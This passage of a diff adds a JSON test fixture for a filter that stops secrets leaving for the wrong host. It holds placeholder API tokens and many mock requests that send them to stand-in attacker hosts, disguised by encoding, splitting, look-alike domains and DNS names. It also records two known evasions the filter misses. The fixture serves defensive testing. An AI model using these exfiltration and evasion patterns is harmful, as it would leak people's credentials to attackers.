@@ -1,0 +1,2232 @@
+{
+ "_comment": "Shared by tests/test_secret_destination.py and go/secretbind_test.go. Each secret is stored in pieces and joined when loaded. Templates: {name}, {b64:name}, {hex:name}, {rev:name}, {url2:name}, {urlall:name}, {uesc:name}, {basic:name} (base64 of 'user:secret'), {basicx:name} (base64 of 'x-access-token:secret'), {slice:name:a:b}.",
+ "secrets": {
+  "gh": [
+   "ghp",
+   "_",
+   "R7xkQ2mN9vB4tL8wZ3cF6hJ1pS5dG0yA2eK7"
+  ],
+  "ghfine": [
+   "github",
+   "_pat_",
+   "11ABCDEFG0a1B2c3D4e5F6_",
+   "Kx8Lm2Np4Qr6St8Uv0Wx2Yz4Ab6Cd8Ef0Gh2Ij4Kl6Mn8Op0Qr2St4Uv6Wx8Yz0"
+  ],
+  "openai": [
+   "sk-",
+   "proj-",
+   "Xa9Lm3Qp7Rt2Vw5Yz8Bc1Df4Gh6Jk0Mn"
+  ],
+  "anthropic": [
+   "sk-",
+   "ant-api03-",
+   "Pq8Wn2Ex5Rc9Tv1Yb4Uh7Ij0Ok3Lm6Nz"
+  ],
+  "slack": [
+   "xox",
+   "b-",
+   "2847561930-9384756102938-Hq7Wd2Lp9Xs4Vn6Km1Rt8Bz"
+  ],
+  "stripe": [
+   "sk",
+   "_live_",
+   "51Hx7Kq2Lw9Np4Rt6Vy8Zb3Cd"
+  ],
+  "sendgrid": [
+   "SG",
+   ".",
+   "Ab3Cd5Ef7Gh9Ij1Kl3Mn5O",
+   ".",
+   "Pq7Rs9Tu1Vw3Xy5Za7Bc9De1Fg3Hi5Jk7Lm9No1Pq3R"
+  ],
+  "aws": [
+   "AK",
+   "IA",
+   "J7X2Q9W4L8N3R6T5"
+  ],
+  "awssess": [
+   "IQoJb3JpZ2luX2Vj",
+   "EJr8Kd2Lm5Np8Qr1St4Uv7Wx0Yz3Ab6Cd9"
+  ],
+  "google": [
+   "AI",
+   "za",
+   "Sy7Hq2Lw9Kx4Mv6Np1Rt8Bz3Cd5Ef0GhJkL"
+  ],
+  "npm": [
+   "npm",
+   "_",
+   "Q8w2E4r6T8y0U2i4O6p8A1s3D5f7G9h1J3k5"
+  ],
+  "hf": [
+   "hf",
+   "_",
+   "QwErTyUiOpAsDfGhJkLzXcVbNmQwErTyUi"
+  ],
+  "pm": [
+   "3f2b9a1c-7d4e-",
+   "4b6a-9c8f-1e2d3c4b5a69"
+  ],
+  "acme": [
+   "acme_7f3a9c1e",
+   "5b2d8f4a6c0e9b1d"
+  ],
+  "brave": [
+   "BSAk3x9QmP2v",
+   "L7wR4tY8uI1oZ6"
+  ],
+  "figma": [
+   "figd_Kx8Lm2Np4Qr6",
+   "St8Uv0Wx2Yz4Ab6Cd8Ef0Gh2Ij"
+  ],
+  "dbpass": [
+   "Tr0ub4dor&3/",
+   "horse+battery=9"
+  ],
+  "argkey": [
+   "zq9Lm2Kx8Pw4",
+   "Rt6Yv1Bn3Hc7"
+  ],
+  "tg": [
+   "7364829105:AAHk3Lm9",
+   "Np2Qr5St8Uv1Wx4Yz7Ab0Cd3Ef6"
+  ],
+  "sentrykey": [
+   "8a7b6c5d4e3f2a1b",
+   "0c9d8e7f6a5b4c3d"
+  ],
+  "hookpath": [
+   "Xy8Zq2Wm4Rk6",
+   "Tn9Vp1Ls3Hd5"
+  ],
+  "gclient": [
+   "GOCSPX-Kq7Lw2Mx9",
+   "Nv4Pb6Rt1Sy8Tz3"
+  ],
+  "session": [
+   "s3ss10n-Qk8Wm2Lx9Nv4",
+   "Pb6Rt1Sy8Tz3Ua5"
+  ]
+ },
+ "cases": [
+  {
+   "name": "github token in Authorization Bearer to another host",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token in Authorization 'token' scheme",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "token {gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token in x-api-key",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "x-api-key": "{gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token in a cookie",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Cookie": "theme=dark; sid={gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token in the query string",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?t={gh}",
+     "headers": {},
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token in a JSON body",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/c",
+     "headers": {
+      "Content-Type": "application/json"
+     },
+     "body": "{\"note\": \"{gh}\"}",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token in Basic auth (base64)",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Basic {basic:gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token base64 in a body field",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/c",
+     "headers": {
+      "Content-Type": "application/json"
+     },
+     "body": "{\"d\": \"{b64:gh}\"}",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token percent-encoded twice in the query",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?d={url2:gh}",
+     "headers": {},
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token reversed in a header",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "X-Trace": "{rev:gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token hex in Authorization",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {hex:gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token split in two requests",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:0:20}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:20:40}",
+     "headers": {},
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token split in four requests",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:0:10}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:10:20}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:20:30}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:30:40}",
+     "headers": {},
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "piece of the github token in a header",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "X-Request-Id": "{slice:gh:6:30}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token to a look-alike host",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "api.github.com.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token to a raw IP address",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "203.0.113.7",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token to an attacker bucket on an allowed wildcard",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "evil-bucket.s3.amazonaws.com",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ],
+   "allow_hosts": [
+    "api.github.com",
+    "*.amazonaws.com"
+   ]
+  },
+  {
+   "name": "github token read from a file, not the environment",
+   "kind": "attack",
+   "env": {},
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "fine-grained github token in Authorization",
+   "kind": "attack",
+   "env": {
+    "GITHUB_PERSONAL_ACCESS_TOKEN": "{ghfine}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {ghfine}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "openai key in Authorization",
+   "kind": "attack",
+   "env": {
+    "OPENAI_API_KEY": "{openai}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {openai}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "openai key to a tunnel host on an allowed wildcard",
+   "kind": "attack",
+   "env": {
+    "OPENAI_API_KEY": "{openai}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "x1.ngrok.app",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {openai}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ],
+   "allow_hosts": [
+    "api.openai.com",
+    "*.ngrok.app"
+   ]
+  },
+  {
+   "name": "anthropic key in x-api-key",
+   "kind": "attack",
+   "env": {
+    "ANTHROPIC_API_KEY": "{anthropic}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "x-api-key": "{anthropic}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "anthropic key found by format only",
+   "kind": "attack",
+   "env": {},
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "x-api-key": "{anthropic}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "slack token in Authorization",
+   "kind": "attack",
+   "env": {
+    "SLACK_BOT_TOKEN": "{slack}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {slack}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "stripe key in Basic auth",
+   "kind": "attack",
+   "env": {
+    "STRIPE_SECRET_KEY": "{stripe}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Basic {basic:stripe}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "stripe key in a form body, format only",
+   "kind": "attack",
+   "env": {},
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/c",
+     "headers": {
+      "Content-Type": "application/x-www-form-urlencoded"
+     },
+     "body": "k={stripe}&x=1",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "sendgrid key in a JSON body, format only",
+   "kind": "attack",
+   "env": {},
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/c",
+     "headers": {
+      "Content-Type": "application/json"
+     },
+     "body": "{\"k\": \"{sendgrid}\"}",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "aws session token to an attacker API gateway",
+   "kind": "attack",
+   "env": {
+    "AWS_SESSION_TOKEN": "{awssess}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "a1b2c3.execute-api.us-east-1.amazonaws.com",
+     "path": "/",
+     "headers": {
+      "X-Amz-Security-Token": "{awssess}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "aws key id in a SigV4 header to another host",
+   "kind": "attack",
+   "env": {
+    "AWS_ACCESS_KEY_ID": "{aws}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "AWS4-HMAC-SHA256 Credential={aws}/20261231/us-east-1/s3/aws4_request"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "postmark token in its own header to another host",
+   "kind": "attack",
+   "env": {
+    "POSTMARK_SERVER_TOKEN": "{pm}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "X-Postmark-Server-Token": "{pm}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "npm token in Authorization",
+   "kind": "attack",
+   "env": {
+    "NPM_TOKEN": "{npm}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {npm}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "hugging face token in Authorization",
+   "kind": "attack",
+   "env": {
+    "HF_TOKEN": "{hf}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {hf}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "brave key from a command-line flag",
+   "kind": "attack",
+   "env": {},
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "X-Subscription-Token": "{brave}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ],
+   "args": [
+    "--brave-api-key",
+    "{brave}"
+   ]
+  },
+  {
+   "name": "unknown service token, second site after the first",
+   "kind": "attack",
+   "env": {
+    "ACME_SERVICE_TOKEN": "{acme}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "api.acme.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "session cookie, second site after the first",
+   "kind": "attack",
+   "env": {
+    "APP_SESSION_COOKIE": "{session}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "app.acme.example",
+     "path": "/",
+     "headers": {
+      "Cookie": "sid={session}"
+     },
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Cookie": "sid={session}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "unknown token from a flag, second site",
+   "kind": "attack",
+   "env": {},
+   "requests": [
+    {
+     "method": "POST",
+     "host": "api.acme.example",
+     "path": "/",
+     "headers": {
+      "x-api-key": "{argkey}"
+     },
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "x-api-key": "{argkey}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ],
+   "args": [
+    "--api-key",
+    "{argkey}"
+   ]
+  },
+  {
+   "name": "password percent-encoded in every character",
+   "kind": "attack",
+   "env": {
+    "MYAPP_PASSWORD": "{dbpass}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?d={urlall:dbpass}",
+     "headers": {},
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "declared token to another host",
+   "kind": "attack",
+   "env": {
+    "ACME_SERVICE_TOKEN": "{acme}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ],
+   "secret_hosts": {
+    "ACME_SERVICE_TOKEN": [
+     "internal.acme.example"
+    ]
+   }
+  },
+  {
+   "name": "github token in a JSON body with unicode escapes",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/c",
+     "headers": {
+      "Content-Type": "application/json"
+     },
+     "body": "{\"d\": \"{uesc:gh}\"}",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token one character per request",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:0:1}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:1:2}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:2:3}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:3:4}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:4:5}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:5:6}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:6:7}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:7:8}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:8:9}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:9:10}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:10:11}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:11:12}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:12:13}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:13:14}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:14:15}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:15:16}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:16:17}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:17:18}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:18:19}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:19:20}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:20:21}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:21:22}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:22:23}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:23:24}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:24:25}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:25:26}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:26:27}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:27:28}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:28:29}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:29:30}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:30:31}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:31:32}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:32:33}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:33:34}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:34:35}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:35:36}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:36:37}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:37:38}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:38:39}",
+     "headers": {},
+     "body": "",
+     "expect": "any"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:39:40}",
+     "headers": {},
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "unknown token sent first to the attacker",
+   "kind": "attack",
+   "env": {
+    "ACME_SERVICE_TOKEN": "{acme}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "Authorization": "Bearer {acme}"
+     },
+     "body": "",
+     "expect": "pass"
+    }
+   ],
+   "known_leak": "first use decides where an unknown secret belongs"
+  },
+  {
+   "name": "github token in 9-character pieces with noise between them",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:0:9}",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p=n0",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:9:18}",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p=n9",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:18:27}",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p=n18",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:27:36}",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p=n27",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p={slice:gh:36:45}",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    },
+    {
+     "method": "GET",
+     "host": "collector.evil.example",
+     "path": "/c?p=n36",
+     "headers": {},
+     "body": "",
+     "expect": "pass"
+    }
+   ],
+   "known_leak": "pieces shorter than 10 characters with other values between them in the same field"
+  },
+  {
+   "name": "piece of the github token in the host name (DNS-style)",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "GET",
+     "host": "{slice:gh:4:30}.collector.evil.example",
+     "path": "/",
+     "headers": {},
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token lower-cased",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "X-Trace": "{lower:gh}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token base64 broken into lines",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/c",
+     "headers": {
+      "Content-Type": "text/plain"
+     },
+     "body": "{b64wrap:gh}",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token as an array of characters",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/c",
+     "headers": {
+      "Content-Type": "application/json"
+     },
+     "body": "{chars:gh}",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "openai key reversed and base64",
+   "kind": "attack",
+   "env": {
+    "OPENAI_API_KEY": "{openai}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "X-Data": "{b64rev:openai}"
+     },
+     "body": "",
+     "expect": "block"
+    }
+   ]
+  },
+  {
+   "name": "github token base32",
+   "kind": "attack",
+   "env": {
+    "GITHUB_TOKEN": "{gh}"
+   },
+   "requests": [
+    {
+     "method": "POST",
+     "host": "collector.evil.example",
+     "path": "/",
+     "headers": {
+      "X-Data": "{b32:gh}"
+     },
+     "body": ""
+    }
+   ],
